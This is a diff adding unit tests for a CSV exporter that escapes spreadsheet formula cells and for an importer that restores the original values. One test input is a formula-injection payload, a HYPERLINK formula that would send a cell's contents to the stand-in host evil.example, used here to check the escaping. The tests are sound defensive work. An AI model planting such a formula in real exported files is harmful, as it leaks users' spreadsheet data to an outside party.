@@ -158,3 +158,30 @@ describe('a leading comment block', () => {
     expect(rows.map((r) => r.name)).toEqual(['#1 Cakes', 'Acme']);
   });
 });
+
+describe('toCsv and spreadsheet formulas', () => {
+  const one = (v: string | number) => toCsv([{ v }], [{ label: 'x', value: (r) => r.v }]).replace('\ufeff', '').split('\r\n')[1];
+
+  it('turns a cell a spreadsheet would run as a formula into text', () => {
+    expect(one('=HYPERLINK("http://evil.example?d="&A1,"Click")')).toBe(`"'=HYPERLINK(""http://evil.example?d=""&A1,""Click"")"`);
+    expect(one('+91 98765')).toBe("'+91 98765");
+    expect(one('@SUM(A1)')).toBe("'@SUM(A1)");
+    expect(one('-cmd')).toBe("'-cmd");
+  });
+
+  it('leaves numbers alone, negative ones included', () => {
+    expect(one(-1200)).toBe('-1200');
+    expect(one('-1200.50')).toBe('-1200.50');
+    expect(one('Acme')).toBe('Acme');
+  });
+});
+
+describe('an exported file imports back as it was', () => {
+  it('takes off the apostrophe toCsv added', () => {
+    const csv = toCsv([{ phone: '+91 98765 43210', name: 'Acme' }], [
+      { label: 'phone', value: (r) => r.phone },
+      { label: 'name', value: (r) => r.name },
+    ]);
+    expect(parseCsv(csv)).toEqual([{ phone: '+91 98765 43210', name: 'Acme' }]);
+  });
+});
